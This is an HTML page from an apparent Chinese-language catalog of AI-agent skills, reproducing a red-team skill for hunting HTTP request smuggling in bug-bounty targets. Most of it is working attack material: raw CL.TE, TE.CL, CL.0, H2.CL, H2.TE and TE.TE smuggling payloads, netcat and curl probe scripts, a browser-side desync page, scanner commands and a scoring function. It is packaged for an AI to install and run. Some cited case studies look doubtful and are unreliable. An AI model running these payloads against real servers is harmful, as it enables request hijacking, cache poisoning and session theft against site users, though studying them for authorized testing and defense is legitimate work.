@@ -1,0 +1,267 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt HTTP request smuggling (CL.TE, TE.CL, H2.CL, H2.TE). Cause: front-end proxy and back-end server disagree on where one request ends and the next begins (Content-Length vs Transfer-Encoding header parsing inconsistenc">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>CL.0 probe — send a POST with smuggled prefix after the body · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>CL.0 probe — send a POST with smuggled prefix after the body</h1>
+<p class="lede">Hunt HTTP request smuggling (CL.TE, TE.CL, H2.CL, H2.TE). Cause: front-end proxy and back-end server disagree on where one request ends and the next begins (Content-Length vs Transfer-Encoding header parsing inconsistenc</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-http-smuggling-50e37fd4c5/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-http-smuggling-50e37fd4c5-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-http-smuggling/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-http-smuggling/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting H1 paid programs running CDN+origin stacks, when targeting load balancer / WAF bypass.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>dig</code>, <code>httpx</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sI https://target/ | grep -i &quot;Server:&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>17. HTTP REQUEST SMUGGLING</h4><blockquote><p>Lowest dup rate. $5K–$30K. PortSwigger research by James Kettle.</p></blockquote><h5>CL.TE (Content-Length front, Transfer-Encoding back)</h5><pre><code class="language-http">POST / HTTP/1.1
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0
+
+SMUGGLED</code></pre><h5>Detection</h5><pre><code>1. Burp extension: HTTP Request Smuggler
+2. Right-click request → Extensions → HTTP Request Smuggler → Smuggle probe
+3. Manual timing: CL.TE probe + ~10s delay = backend waiting for rest of body</code></pre><h5>Impact Chain</h5><pre><code>Poison next request → access admin as victim
+Steal credentials → capture victim&#x27;s session
+Cache poisoning → stored XSS at scale</code></pre><hr><h4>Target-Suitability Matrix (2026 reality check)</h4><p>The classic CL.TE / TE.CL payloads are NOT universally exploitable in 2026. Modern proxies are RFC 9112 strict by default. Fingerprint the front-end BEFORE investing time.</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Front-end</th><th scope="col" style="text-align:left">CL.TE</th><th scope="col" style="text-align:left">TE.CL</th><th scope="col" style="text-align:left">H2.CL</th><th scope="col" style="text-align:left">H2.TE</th><th scope="col" style="text-align:left">Notes</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Nginx &gt;= 1.21</strong></td><td style="text-align:left">NO</td><td style="text-align:left">NO</td><td style="text-align:left">partial (H2 ingress)</td><td style="text-align:left">partial</td><td style="text-align:left">Common configurations reject ambiguous CL+TE requests, but behavior still depends on the complete proxy chain.</td></tr><tr><td style="text-align:left"><strong>Caddy 2.x</strong></td><td style="text-align:left">NO</td><td style="text-align:left">NO</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">Hardened by default</td></tr><tr><td style="text-align:left"><strong>Envoy ≥ 1.20</strong></td><td style="text-align:left">NO</td><td style="text-align:left">NO</td><td style="text-align:left">partial</td><td style="text-align:left">partial</td><td style="text-align:left">Hardened in most paths</td></tr><tr><td style="text-align:left"><strong>HAProxy ≤ 2.4</strong></td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left"><strong>Vulnerable</strong>, see CVE-2021-40346</td></tr><tr><td style="text-align:left"><strong>AWS ALB + specific upstream</strong></td><td style="text-align:left">partial</td><td style="text-align:left">partial</td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">Several disclosed-paid reports 2022-2024</td></tr><tr><td style="text-align:left"><strong>Cloudflare → S3 / Lambda chains</strong></td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">H2-downgrade attacks remain viable</td></tr><tr><td style="text-align:left"><strong>Older F5 BIG-IP (TMM &lt; 16)</strong></td><td style="text-align:left">✓</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">Vendor advisories</td></tr><tr><td style="text-align:left"><strong>Citrix ADC / NetScaler (older firmware)</strong></td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">Disclosed in 2020-2022</td></tr><tr><td style="text-align:left"><strong>Squid 3.x</strong></td><td style="text-align:left">✓</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">Older deployments</td></tr><tr><td style="text-align:left"><strong>Apache Traffic Server (older)</strong></td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">PortSwigger research</td></tr><tr><td style="text-align:left"><strong>Custom Python / Go proxies</strong></td><td style="text-align:left">✓</td><td style="text-align:left">✓</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">Frequently miss RFC enforcement</td></tr></tbody></table></div><h5>Operator fingerprint quick-check</h5><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sI https://target/ | grep -i &quot;Server:&quot;</code></pre><ul><li><code>nginx/1.21+</code>, <code>Caddy</code>, <code>envoy</code> → CL/TE classic is dead — pivot to H2.CL/H2.TE if the front-end speaks HTTP/2, or look for legacy proxies upstream</li><li><code>HAProxy</code>, header points to AWS/CDN → run the full payload matrix</li><li>No Server header → assume hardened, but run a single quick <code>space-before-colon</code> probe; if it doesn&#x27;t 400, dig deeper</li></ul><h5>H2.CL / H2.TE (the modern dominant vector)</h5><p>H2-downgrade smuggling attacks rely on the front-end speaking HTTP/2 to the client and HTTP/1.1 to origin. The downgrade introduces CL/TE confusion because HTTP/2&#x27;s frame-length headers don&#x27;t survive the conversion cleanly. Most CDN+origin chains in 2024-2026 use this exact topology.</p><p>Tools that send HTTP/2 raw frames (Burp Pro&#x27;s HTTP Request Smuggler extension, <code>h2csmuggler</code>, <code>smuggler.py</code>) are the right starting point against CDN-fronted targets. Avoid HTTP/1.1-only test clients (curl, raw sockets) against H2-front-ended targets — you&#x27;ll send the wrong protocol entirely.</p><hr><h5>CL.0 Desync (Content-Length ignored by backend)</h5><p>Also called &quot;CL.0&quot; or &quot;ignored Content-Length&quot;. The front-end reads Content-Length and forwards the body. The backend does NOT parse Content-Length — it reads until connection close. This leaves the body bytes dangling as the start of the next request on a keep-alive connection.</p><p><strong>Detection with raw socket:</strong></p><pre><code class="language-bash"># CL.0 probe — send a POST with smuggled prefix after the body
+# The backend ignores CL and treats the smuggled bytes as the next request
+{
+  echo -en &#x27;POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 6\r\nConnection: keep-alive\r\n\r\nSMUGGL&#x27;
+  sleep 2
+  echo -en &#x27;GET /404 HTTP/1.1\r\nHost: target.com\r\nConnection: close\r\n\r\n&#x27;
+} | nc -w 10 target.com 443</code></pre><p><strong>Curl-based blind probe:</strong></p><pre><code class="language-bash"># CL.0 timing probe: delay on backend indicates CL ignored
+curl --max-time 30 --connect-timeout 10 -s --raw -X POST &quot;https://target.com/&quot; \
+  -H &quot;Transfer-Encoding: chunked&quot; \
+  -H &quot;Content-Length: 4&quot; \
+  -d $&#x27;x&#x27; \
+  --max-time 15 \
+  -w &quot;\nHTTP_CODE: %{http_code}\nTIME: %{time_total}\n&quot;</code></pre><p><strong>When CL.0 is most likely:</strong></p><ul><li>Custom Go/Python/Rust backends that use <code>http.Handler</code> with <code>r.Body.Read</code> but don&#x27;t enforce CL</li><li>PHP-FPM behind a proxy (PHP ignores CL on POST when <code>max_input_vars</code> not hit)</li><li>Server-Timing header leaks internal proxy processing</li></ul><p><strong>Key indicator:</strong> A POST request with mismatched CL that does NOT return HTTP 400. The backend swallowed a wrong Content-Length without complaint.</p><hr><h5>H2.CL Desync (HTTP/2 → HTTP/1.1 CL Injection)</h5><p>The attacker sends an HTTP/2 request containing a <code>content-length</code> header. The HTTP/2 front-end trusts its own frame-length to delimit the request and passes the CL header through to the HTTP/1.1 backend. The backend then uses the downgraded CL header for delimitation, while the front-end already consumed the full frame — creating a desync on the upstream HTTP/1.1 connection.</p><p><strong>Netflix $20k case study (HackerOne 2021-2022):</strong></p><ul><li>Researcher @defparam identified that Netflix&#x27;s HTTP/2 termination layer forwarded <code>content-length</code> headers into HTTP/1.1 upstream connections</li><li>The HTTP/2 frame length was 0 (no body), but the injected <code>content-length: 50</code> header told the backend to expect 50 more bytes</li><li>Front-end forwarded the next request&#x27;s bytes as the &quot;body&quot; of the smuggled request</li><li>Impact: cache poisoning of Netflix&#x27;s API responses, session hijacking on shared upstream connections</li><li>Bounty: $20,000. Fixed by stripping <code>content-length</code> from all H2→H1.1 downgraded requests.</li></ul><p><strong>Detection with h2csmuggler:</strong></p><pre><code class="language-bash"># Install h2csmuggler
+pip install h2csmuggler
+
+# Probe H2.CL with a delay-based detector
+h2csmuggler.py -x https://target.com --h2cl --method GET --path &quot;/&quot; \
+  --smuggled-path &quot;/api/internal/admin&quot; \
+  --smuggled-host &quot;target.com&quot; \
+  --delay 5</code></pre><p><strong>Manual Burp probe:</strong></p><ol><li>Burp → Repeater → switch protocol to HTTP/2</li><li>Remove <code>:method</code> pseudo-header body length (set to 0)</li><li>Add <code>content-length: 100</code> as a regular header</li><li>Place the smuggled request in the <code>DATA</code> frame after the headers</li><li>Send → observe if a subsequent request triggers a 404 to <code>/smuggled-path</code></li></ol><hr><h5>H2.TE Desync (HTTP/2 Transfer-Encoding Injection)</h5><p>HTTP/2 officially removes <code>Transfer-Encoding</code> — it uses frame-length exclusively. But when a front-end downgrades H2→H1.1 and permits <code>transfer-encoding: chunked</code> to survive the conversion, the H1.1 backend uses TE and waits for chunk boundaries. The attacker sends a complete H2 frame (front-end satisfied) plus a chunked body that the backend never finishes reading → next request bytes consume the chunk body.</p><p><strong>AWS ALB case study (Albibir, 2023):</strong></p><ul><li>Researcher discovered that AWS Application Load Balancer (ALB) when configured with HTTP/2 listener → HTTP/1.1 target groups, would pass <code>transfer-encoding</code> headers from HTTP/2 requests into the HTTP/1.1 upstream</li><li>ALB correctly terminated H2 using frame-length, but included TE: chunked in the H1.1 upstream request</li><li>The Nginx/HTTPD origin would then interpret the body as chunked — 0\r\n\r\n ends the chunk, and subsequent bytes form a smuggled HTTP request</li><li>Impact: full cache poisoning of ALB-cached responses, credential theft across ALB-connected microservices</li><li>Disclosure: patched by AWS after confirmed reproduction — ALB now strips TE headers on downgrade</li><li>Pattern similar to CVE-2022-22963 (Spring Cloud Function) leveraging proxy desync</li></ul><p><strong>Detection:</strong></p><pre><code class="language-bash"># H2.TE probe with h2csmuggler
+h2csmuggler.py -x https://target.com --h2te --method POST --path &quot;/&quot; \
+  --body &quot;0\r\n\r\nGET /admin HTTP/1.1\r\nHost: target.com\r\n\r\n&quot; \
+  --delay 10
+
+# Manual H2.TE via Burp (Repeater → HTTP/2):
+# 1. Add header: transfer-encoding: chunked
+# 2. Body: &quot;0\r\n\r\nGET /404 HTTP/1.1\r\nHost: target.com\r\n\r\n&quot;
+# 3. The DATA frame has full body, but backend reads chunked encoding
+# 4. Follow with a real GET / → expect 404 for /404</code></pre><p><strong>When ALB is vulnerable:</strong></p><ul><li>ALB listener protocol: HTTPS (HTTP/2)</li><li>Target group protocol: HTTP/1.1</li><li>Origin server parsing chunked encoding on keep-alive connections</li><li>Verify with: <code>curl -si https://target/ | grep -i &quot;server:&quot;</code> — if no explicit ALB header, test anyway</li></ul><hr><h5>TE.TE Obfuscation (Header Smuggling)</h5><p>When both front-end and back-end support Transfer-Encoding, but parse the header differently, obfuscation variants can make one side see TE while the other ignores it.</p><p><strong>Variant matrix:</strong></p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Variant</th><th scope="col" style="text-align:left">Header</th><th scope="col" style="text-align:left">Front-end behavior</th><th scope="col" style="text-align:left">Back-end behavior</th></tr></thead><tbody><tr><td style="text-align:left">Chunked + space</td><td style="text-align:left"><code>Transfer-Encoding : chunked</code></td><td style="text-align:left">Space after name → ignores TE</td><td style="text-align:left">Reads TE correctly</td></tr><tr><td style="text-align:left">Tab injection</td><td style="text-align:left"><code>Transfer-Encoding:\tchunked</code></td><td style="text-align:left">Tab before value → skips TE</td><td style="text-align:left">Reads chunked</td></tr><tr><td style="text-align:left">Double header</td><td style="text-align:left"><code>Transfer-Encoding: x</code> + <code>Transfer-Encoding: chunked</code></td><td style="text-align:left">Picks first → skips</td><td style="text-align:left">Picks last → uses chunked</td></tr><tr><td style="text-align:left">x-chunked</td><td style="text-align:left"><code>Transfer-Encoding: xchunked</code></td><td style="text-align:left">No match → no TE</td><td style="text-align:left">Tolerant → reads chunked</td></tr><tr><td style="text-align:left">Random padding</td><td style="text-align:left"><code>Transfer-Encoding: chunked\r\nTransfer-Encoding: identity</code></td><td style="text-align:left">Takes first (identity) → no TE</td><td style="text-align:left">Takes last (chunked) → TE</td></tr><tr><td style="text-align:left">Pre-header junk</td><td style="text-align:left"><code>Transfer-Encoding:\r\n chunked</code></td><td style="text-align:left">Line folding → ignores</td><td style="text-align:left">Reads as chunked</td></tr><tr><td style="text-align:left">Obsolete line fold</td><td style="text-align:left"><code>Transfer-Encoding:\r\n chunked</code></td><td style="text-align:left">RFC 7230 obsolete folding → ignore</td><td style="text-align:left">Tolerant parsers accept</td></tr><tr><td style="text-align:left">Mixed case</td><td style="text-align:left"><code>Transfer-Encoding: ChuNkEd</code></td><td style="text-align:left">Strict lowercase check → ignores</td><td style="text-align:left">Case-insensitive → accepts</td></tr></tbody></table></div><p><strong>Detection script:</strong></p><pre><code class="language-bash"># TE.TE probe: tab injection
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://target.com/&quot; \
+  -H &quot;Transfer-Encoding:\tchunked&quot; \
+  -H &quot;Content-Length: 4&quot; \
+  -d $&#x27;0\r\n\r\n&#x27; \
+  -w &quot;HTTP_CODE: %{http_code}\n&quot; \
+  --max-time 10
+
+# TE.TE probe: space before colon
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://target.com/&quot; \
+  -H &quot;Transfer-Encoding : chunked&quot; \
+  -H &quot;Content-Length: 4&quot; \
+  -d $&#x27;0\r\n\r\n&#x27; \
+  -w &quot;HTTP_CODE: %{http_code}\n&quot;
+
+# TE.TE probe: double header (front picks first, back picks last)
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://target.com/&quot; \
+  -H &quot;Transfer-Encoding: x&quot; \
+  -H &quot;Transfer-Encoding: chunked&quot; \
+  -H &quot;Content-Length: 4&quot; \
+  -d $&#x27;0\r\nSMUGGLED\r\n&#x27; \
+  -w &quot;HTTP_CODE: %{http_code}\n&quot;
+
+# TE.TE probe: X-chunked variant
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://target.com/&quot; \
+  -H &quot;Transfer-Encoding: xchunked&quot; \
+  -d $&#x27;0\r\n\r\nGET /404 HTTP/1.1\r\nHost: target.com\r\n\r\n&#x27; \
+  --max-time 10</code></pre><p><strong>Interpretation:</strong></p><ul><li>HTTP 400 on the obfuscated header → front-end is strict (RFC 9112-compliant)</li><li>HTTP 200 but no desync → backend accepted TE but doesn&#x27;t have the opposite parser behavior</li><li>Timeout or follow-up request returns smuggled response → confirmed TE.TE desync</li></ul><hr><h5>Client-Side Desync (Browser-Powered Smuggling)</h5><p>Discovered by James Kettle (PortSwigger, 2023). Instead of smuggling from a direct connection, the attacker uses a victim&#x27;s browser to send a crafted POST request with <code>Connection: keep-alive</code> and a body that the proxy thinks is complete but the backend treats as partial. The browser&#x27;s connection to the proxy is then poisoned — the victim&#x27;s next request on that connection gets the smuggled response.</p><p><strong>Key difference from server-side desync:</strong> The browser is the smuggler. The proxy and backend are the victims. No direct socket needed.</p><p><strong>Mechanism:</strong></p><ol><li>Attacker hosts a page with <code>fetch(&#x27;https://vuln-proxy/&#x27;, { method: &#x27;POST&#x27;, body: &#x27;0\r\n\r\nGET /login HTTP/1.1\r\nHost: vuln-proxy\r\n\r\n&#x27;, mode: &#x27;cors&#x27; })</code> (or <code>no-cors</code> with <code>keepalive: true</code>)</li><li>Browser sends the POST. The front-end proxy considers the body consumed by Content-Length.</li><li>Backend reads the body using a different parser (or Connection: keep-alive with no CL) and sees the carriage returns as request boundaries.</li><li>Victim&#x27;s next request (a real GET /index.html) lands after the smuggled prefix → response to the smuggled request gets returned to the victim.</li></ol><p><strong>Detection:</strong></p><pre><code class="language-bash"># Serve a test page that fires a desync probe from the browser
+cat &gt; /tmp/csd-test.html &lt;&lt; &#x27;EOF&#x27;
+&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+&lt;body&gt;
+&lt;script&gt;
+// Client-Side Desync probe — sends a POST with dangling body bytes
+fetch(&#x27;https://target.com/&#x27;, {
+  method: &#x27;POST&#x27;,
+  mode: &#x27;no-cors&#x27;,  // keepalive needed for connection reuse
+  keepalive: true,
+  headers: {&#x27;Content-Type&#x27;: &#x27;application/x-www-form-urlencoded&#x27;},
+  body: &#x27;0\r\n\r\nGET /smuggled HTTP/1.1\r\nHost: target.com\r\nConnection: close\r\n\r\n&#x27;
+});
+
+// Follow-up fetch to see if connection was poisoned
+setTimeout(() =&gt; {
+  fetch(&#x27;/dashboard&#x27;)
+    .then(r =&gt; r.text())
+    .then(t =&gt; console.log(&#x27;DASHBOARD RESPONSE:&#x27;, t.substring(0, 200)));
+}, 1000);
+&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+EOF
+
+# Start a local server to serve the page
+python3 -m http.server 8888 --directory /tmp/
+# Then open http://localhost:8888/csd-test.html in a browser pointed at target</code></pre><p><strong>Client-Side Desync prerequisites:</strong></p><ul><li>Proxy supports HTTP/1.1 keep-alive and connection reuse</li><li>Backend does NOT consume the full body (CL ignored or chunking mismatch)</li><li>Browser CORS policy allows <code>no-cors</code> + <code>keepalive: true</code> (always allowed)</li><li>Victim browser must already have an open connection to the proxy (keep-alive pool)</li></ul><p><strong>Detection via curl simulation:</strong></p><pre><code class="language-bash"># Simulate what the browser sends — POST with body, then GET on same connection
+{
+  echo -en &#x27;POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 30\r\nContent-Type: text/plain\r\nConnection: keep-alive\r\n\r\n&#x27;
+  echo -en &#x27;0\r\n\r\nGET /smuggled HTTP/1.1\r\nHost: target.com\r\n&#x27;
+  sleep 1
+  echo -en &#x27;GET /dashboard HTTP/1.1\r\nHost: target.com\r\nConnection: close\r\n\r\n&#x27;
+} | nc -w 10 target.com 80</code></pre><hr><h5>HTTP Anomaly Rank (HA Rank)</h5><p>A 0–5 scoring system to quantify a target&#x27;s susceptibility to HTTP desync smuggling. Higher is more dangerous.</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Score</th><th scope="col" style="text-align:left">Label</th><th scope="col" style="text-align:left">Criteria</th><th scope="col" style="text-align:left">Action</th></tr></thead><tbody><tr><td style="text-align:left"><strong>0</strong></td><td style="text-align:left">Immune</td><td style="text-align:left">RFC 9112 strict; returns 400 on any CL+TE combination; H2→H1.1 strips all body headers</td><td style="text-align:left">Move on</td></tr><tr><td style="text-align:left"><strong>1</strong></td><td style="text-align:left">Low</td><td style="text-align:left">Returns 200 for CL+TE but no desync observed; H2 downgrade tested negative</td><td style="text-align:left">Note and skip</td></tr><tr><td style="text-align:left"><strong>2</strong></td><td style="text-align:left">Moderate</td><td style="text-align:left">CL+TE accepted; timing probes show slight connection stutter; H2 desync negative</td><td style="text-align:left">Run automated scanner</td></tr><tr><td style="text-align:left"><strong>3</strong></td><td style="text-align:left">High</td><td style="text-align:left">CL/CL.0 or TE obfuscation confirmed via timing probe; H2.CL or H2.TE shows partial desync</td><td style="text-align:left">Full manual exploit chain</td></tr><tr><td style="text-align:left"><strong>4</strong></td><td style="text-align:left">Critical</td><td style="text-align:left">Desync confirmed with follow-up response capture on second request; cache poisoning possible</td><td style="text-align:left">Drop everything. Full chain PoC</td></tr><tr><td style="text-align:left"><strong>5</strong></td><td style="text-align:left">Emergency</td><td style="text-align:left">Verified cache poisoning OR credential theft on production keep-alive pool; multiple upstream connections affected</td><td style="text-align:left">Immediate disclosure report</td></tr></tbody></table></div><p><strong>Quick HA Rank calculator:</strong></p><pre><code class="language-bash"># HA Rank automation (bash one-liner — run against target)
+function ha_rank() {
+  local t=$1
+  local score=0
+  # Test 1: CL+TE coexistence → does the server 400?
+  curl --max-time 30 --connect-timeout 10 -sk -m 10 -X POST &quot;$t/&quot; -H &quot;Content-Length: 4&quot; -H &quot;Transfer-Encoding: chunked&quot; -d $&#x27;x&#x27; -w &quot;%{http_code}&quot; | grep -q 400 &amp;&amp; echo &quot;CL+TE → 400 (RFC strict)&quot; || { echo &quot;CL+TE → accepted (+1)&quot;; score=$((score+1)); }
+  # Test 2: Timing desync probe
+  timeout 15 curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$t/&quot; -H &quot;Transfer-Encoding: chunked&quot; -d $&#x27;0\r\n\r\nGET / HTTP/1.1\r\nHost: x\r\n\r\n&#x27; -w &quot;%{time_total}&quot; 2&gt;/dev/null | awk &#x27;{if ($1 &gt; 5) print &quot;Timing desync (+2)&quot;; else print &quot;No timing desync&quot;}&#x27;
+  # Test 3: TE.TE obfuscation (tab injection)
+  curl --max-time 30 --connect-timeout 10 -sk -m 10 -X POST &quot;$t/&quot; -H $&#x27;Transfer-Encoding:\tchunked&#x27; -d $&#x27;0\r\n\r\n&#x27; -w &quot;%{http_code}&quot; | grep -q 400 &amp;&amp; echo &quot;TE.TE tab → blocked&quot; || echo &quot;TE.TE tab → accepted (+1)&quot;
+  # Test 4: H2.CL if H2 available
+  which h2csmuggler 2&gt;/dev/null &amp;&amp; h2csmuggler.py -x &quot;$t&quot; --h2cl --method GET --path &quot;/&quot; --delay 3 2&gt;&amp;1 | grep -q &quot;VULNERABLE&quot; &amp;&amp; { echo &quot;H2.CL vulnerable (+2)&quot;; score=$((score+2)); }
+  echo &quot;--- HA Rank: $score/5 ---&quot;
+}
+# Usage:
+# ha_rank https://target.com</code></pre><hr><h5>Detection Methodology (Stack-Based Testing)</h5><p>Match the test variant to the detected or assumed stack. Do NOT fire all payloads at every target — wasted requests burn recon time.</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Detected stack</th><th scope="col" style="text-align:left">Primary test</th><th scope="col" style="text-align:left">Secondary test</th><th scope="col" style="text-align:left">Skip</th></tr></thead><tbody><tr><td style="text-align:left"><strong>nginx 1.21+</strong></td><td style="text-align:left">H2.CL (if H2 enabled)</td><td style="text-align:left">H2.TE</td><td style="text-align:left">CL.TE, TE.CL, CL.0</td></tr><tr><td style="text-align:left"><strong>Caddy 2.x</strong></td><td style="text-align:left">H2.TE (H2 default)</td><td style="text-align:left">—</td><td style="text-align:left">All others</td></tr><tr><td style="text-align:left"><strong>HAProxy ≤ 2.4</strong></td><td style="text-align:left">CL.TE</td><td style="text-align:left">TE.CL, TE.TE obfuscation</td><td style="text-align:left">H2 (no H2 support)</td></tr><tr><td style="text-align:left"><strong>Envoy 1.20+</strong></td><td style="text-align:left">H2.CL (if H2 fronting)</td><td style="text-align:left">CL.0 (custom upstream)</td><td style="text-align:left">CL.TE, TE.CL</td></tr><tr><td style="text-align:left"><strong>AWS ALB</strong></td><td style="text-align:left">H2.TE</td><td style="text-align:left">H2.CL, CL.0</td><td style="text-align:left">CL.TE (ALB strips TE on H1)</td></tr><tr><td style="text-align:left"><strong>Cloudflare</strong></td><td style="text-align:left">H2.CL (downgrade to origin)</td><td style="text-align:left">H2.TE</td><td style="text-align:left">CL.TE (CF edge is RFC strict)</td></tr><tr><td style="text-align:left"><strong>Akamai</strong></td><td style="text-align:left">TE.TE obfuscation</td><td style="text-align:left">H2.CL</td><td style="text-align:left">CL.TE</td></tr><tr><td style="text-align:left"><strong>Fastly</strong></td><td style="text-align:left">CL.0 (known Fastly behavior)</td><td style="text-align:left">H2.TE</td><td style="text-align:left">TE.CL</td></tr><tr><td style="text-align:left"><strong>Apache httpd 2.4</strong></td><td style="text-align:left">TE.TE obfuscation</td><td style="text-align:left">CL.TE</td><td style="text-align:left">H2.CL (no native H2)</td></tr><tr><td style="text-align:left"><strong>Custom Go/Python proxy</strong></td><td style="text-align:left">CL.0</td><td style="text-align:left">CL.TE, TE.TE</td><td style="text-align:left">H2 unless confirmed</td></tr><tr><td style="text-align:left"><strong>Java/Tomcat behind proxy</strong></td><td style="text-align:left">H2.TE</td><td style="text-align:left">CL.0</td><td style="text-align:left">TE.CL (Tomcat rejects TE)</td></tr></tbody></table></div><p><strong>General workflow:</strong></p><pre><code class="language-bash"># Step 1: Fingerprint the stack
+curl --max-time 30 --connect-timeout 10 -sI &quot;https://target.com/&quot; | grep -iE &quot;^(server:|via:|x-powered-by:|x-served-by:|cf-ray:|akamai|fastly)&quot;
+# Or use httpx for stack detection
+httpx -u &quot;https://target.com/&quot; -td -sc -server
+
+# Step 2: Quick RFD (Request Fingerprint Detection) — does the endpoint return 400 on garbage?
+curl --max-time 30 --connect-timeout 10 -s -m 5 -X PURGE &quot;https://target.com&quot; -w &quot;%{http_code}&quot;  # 405 → alive; 400 → strict
+
+# Step 3: Based on stack (table above), run primary and secondary probes
+# Step 4: If timing delta &gt; 3s on any probe, escalate to HA Rank scoring
+# Step 5: On HA Rank ≥ 3, write the full exploit chain</code></pre><hr><h5>Tools</h5><h6>smuggler.py (PortSwigger / defparam)</h6><p>The original Python3 CL.TE/TE.CL fuzzer. Supports multi-threaded scanning and auto-detection.</p><pre><code class="language-bash"># Install
+git clone https://github.com/defparam/smuggler.git /tools/smuggler
+cd /tools/smuggler &amp;&amp; pip install -r requirements.txt
+
+# Basic scan — test all payloads against a target
+python3 smuggler.py -u &quot;https://target.com/&quot; -m POST --timeout 10
+
+# Specific variant scan
+python3 smuggler.py -u &quot;https://target.com/&quot; -m POST --cl-te --timeout 15
+
+# Output vulnerable requests to file for manual replay
+python3 smuggler.py -u &quot;https://target.com/&quot; -m POST -o /tmp/smuggler_results.txt
+
+# With custom header (e.g., bypassing WAF by doubling Host)
